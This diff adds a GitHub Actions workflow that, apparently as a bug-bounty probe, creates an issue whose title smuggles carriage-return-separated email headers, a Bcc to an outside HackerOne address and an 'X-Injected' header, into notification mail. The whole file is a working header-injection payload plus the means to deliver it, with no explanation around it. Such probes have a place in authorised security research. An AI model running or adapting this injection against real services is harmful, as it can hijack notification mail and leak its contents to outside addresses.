@@ -1,0 +1,14 @@
+name: r10 mail probe
+on: workflow_dispatch
+permissions:
+  issues: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: create CR-title issue
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          TITLE=$'r10 mail probe\rBcc: qloo@wearehackerone.com\rX-Injected: yes'
+          gh api repos/${GITHUB_REPOSITORY}/issues -f title="$TITLE" -f body="bot CR title probe"
